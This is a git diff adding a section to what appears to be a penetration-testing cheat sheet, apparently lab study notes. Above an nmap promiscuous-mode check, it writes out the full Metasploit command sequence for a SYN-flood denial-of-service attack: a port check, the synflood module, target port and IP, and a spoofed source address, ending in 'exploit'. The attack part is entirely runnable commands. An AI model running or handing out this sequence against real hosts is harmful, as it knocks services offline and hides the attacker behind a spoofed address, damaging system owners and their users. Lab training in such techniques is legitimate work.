@@ -85,3 +85,27 @@ Enable aggressive scan by using `-A` option.
 | Command | Service | Note |
 |--|--|--|
 | `nmap --script=sniffer-detect 10.10.1.19` || Check if the target system is in promiscuous mode. |
+
+# Denial-of-Service
+
+## Perform a DoS Attack (SYN Flooding) on a Target Host using Metasploit
+
+```bash
+# check victim
+nmap -p 21 10.10.1.11
+
+# attack
+msfconsole
+use auxiliary/dos/tcp/synflood
+show options
+
+set RPORT 21
+
+# Target IP Address
+set RHOST 10.10.1.11
+
+# Spoofable IP Address
+set SHOST 10.10.1.19
+
+exploit
+```
